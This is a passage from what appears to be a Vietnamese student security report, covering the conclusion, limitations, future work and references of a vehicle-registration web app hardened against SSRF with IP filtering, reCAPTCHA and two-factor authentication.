+đơnthuần.Bêncạnhđó,cáclớpbảomậtCaptchavà2FAhoạtđộngtrơntru,tạo
+nênmộthệthốngđăngkýphươngtiệnantoànvàđángtincậy.
+Downloaded by 07 Công ??c (lecongduc17032005@gmail.com)
+Scan to open on Studeersnel
+lOMoARcPSD|35192682
+
+===== 44 =====
+35
+KẾT LUẬN
+ Kết quả đạt được:
+Đề tài đã hoàn thành xuất sắc các mục tiêu nghiên cứu ban đầu, đặc biệt
+trong việc xây dựng một kiến truc bảo mật toàn diện cho chức năng đăng ký
+phươngtiệntrựctuyến.Cáckếtquảchínhbaogồm:
+ Phân tích chuyên sâu: Đã làm rõ cơ chế hoạt động tinh vi của lỗ hổng
+SSRF và các kỹ thuật tấn công nâng cao (Bypass filter, Obfuscation)
+thườngbịbỏquatrongquytrìnhpháttriểnphầnmềmthôngthường.
+ Xây dựng Giải pháp Chống SSRF triệt để: Đã triển khai thành công quy
+trình xử lý upload an toàn theo mô hình 4 bước: Kiểm tra giao thức
+(Protocol Check) -> Phân giải tên miền (DNS Resolution) -> Lọc IP nội
+bộ (Private IP Filtering) -> Vô hiệu hóa chuyển hướng (Disable
+Redirects). Giải pháp này đã ngăn chặn hiệu quả việc truy cập trái phép
+vàotàinguyênnộibộ(Localhost,PrivateNetwork).
+ Triển khai Bảo mật Đa lớp (Defense in Depth): Đã tích hợp thành công
+các công nghệ định danh hiện đại. Cụ thể, Google reCAPTCHA giup
+loại bỏ các truy cập tự động (Bot), và xác thực hai yếu tố (2FA - TOTP)
+đảm bảo an toàn tuyệt đối cho tài khoản người dùng ngay cả khi lộ mật
+khẩu.
+ Kiểm chứng thực tế: Kết quả thực nghiệm cho thấy hệ thống hoạt động
+ổn định, ngăn chặn 100% các payload tấn công SSRF vào mạng nội bộ
+vàMetadataCloudtrongmôitrườnggiảlập.
+ Hạn chế:
+Mặc dù hệ thống đã vận hành an toàn với các kịch bản phổ biến, đề tài
+vẫncòntồntạimộtsốđiểmhạnchếkháchquancầnkhắcphục:
+ Phạm vi bộ lọc IP (Blacklist Coverage): Danh sách chặn (Blacklist) hiện
+tại tập trung chủ yếu vào các dải mạng IPv4 và một số dải IPv6 cơ bản.
+Việc bao phủ toàn diện các dải mạng đặc thù hoặc các biến thể IP hiếm
+gặpcủaIPv6chưađượctốiưuhóahoàntoàn.
+Downloaded by 07 Công ??c (lecongduc17032005@gmail.com)
+Scan to open on Studeersnel
+lOMoARcPSD|35192682
+
+===== 45 =====
+36
+ Kỹ thuật DNS Rebinding nâng cao: Giải pháp hiện tại dựa trên logic
+kiểm tratuần tự (Check-then-Fetch). Mặc dù đãgiảmthiểu rủi ro, nhưng
+về lý thuyết vẫn có thể bị vượt qua bởi kỹ thuật tấn công Time-of-Check
+toTime-of-Use(TOCTOU)nếukẻtấncôngkiểmsoátmáychủDNSvới
+độtrễcựcthấp.
+ Hướng phát triển và mở rộng:
+Đểnângcaotínhbềnvữngvàkhảnăngphòngthủcủahệthốngtrongmôi
+trườngthựctếphứctạp,nhómđềxuấtcáchướngnghiêncứutiếptheo:
+ Triển khai Cô lập mạng (Network Segregation): Thay vì chỉ dựa vào
+Codeđểchặn,cần thiếtkếlạihạtầngmạngbằngcáchđặtmáychủxửlý
+ảnh vào một VLAN riêng biệt (DMZ), cấu hình Firewall chặn cứng toàn
+bộkếtnốitừVLANnàysangmạngnộibộchứaDatabase.
+ Kiểm soát Egress Traffic bằng Proxy: Nghiên cứu áp dụng mô hình
+Sidecar Proxy (như Envoy hoặc Squid Proxy) để quản lý tập trung toàn
+bộ lưu lượng mạng đi ra. Điều này giup loại bỏ gánh nặng xử lý bảo mật
+tạitầngứngdụngvàtránhđượccáclỗilogiclậptrình.
+ Tự động hóa cập nhật Threat Intelligence: Tích hợp các nguồn dữ liệu
+tìnhbáoanninhmạngđểtự độngcậpnhậtdanhsáchcácIP/Domainđộc
+hại,giuphệthốngchủđộngphòngvệtrướccáccuộctấncôngmới.
+Tóm lại, đề tài đã thành công trong việc xây dựng một ứng dụng web
+đăng ký phương tiện vừa đảm bảo tính tiện ích, vừa tuân thủ nghiêm ngặt các
+tiêu chuẩn an toàn thông tin, tạo tiền đề vững chắc cho việc triển khai các dịch
+vụcôngtrựctuyếnantoàn.
+Downloaded by 07 Công ??c (lecongduc17032005@gmail.com)
+Scan to open on Studeersnel
+lOMoARcPSD|35192682
+
+===== 46 =====
+37
+TÀI LIỆU THAM KHẢO
+[1]. Mike Harwood, Ron Price (2022). Internet and Web Application Security
+3rd Edition. Jones & Bartlett Learning.UnitedStates.
+[2].WilliamStallings. Cryptography and Network Security.PrenticeHall,2011.
+[3]. Simson Garfinkel, Gene Spafford. Web Security, Privacy & Commerce.
+O’Reilly,2001.
+[4]. Mario Casciaro, Luciano Mammino (2020). Node.js Design Patterns.
+Packt Publishing.
+[5]. Alex Banks, Eve Porcello. Learning React: Modern Patterns for
+Developing React Apps.O'ReillyMedia.
+[6]. Bikramaditya Singhal, Gautam Dhameja, Priyansu Sekhar Panda
+(Contributor) (2018). Beginning Blockchain: A Beginner's Guide to Building
+Blockchain Solutions.Apress,UnitedStates.
+Downloaded by 07 Công ??c (lecongduc17032005@gmail.com)
+Scan to open on Studeersnel
+lOMoARcPSD|35192682
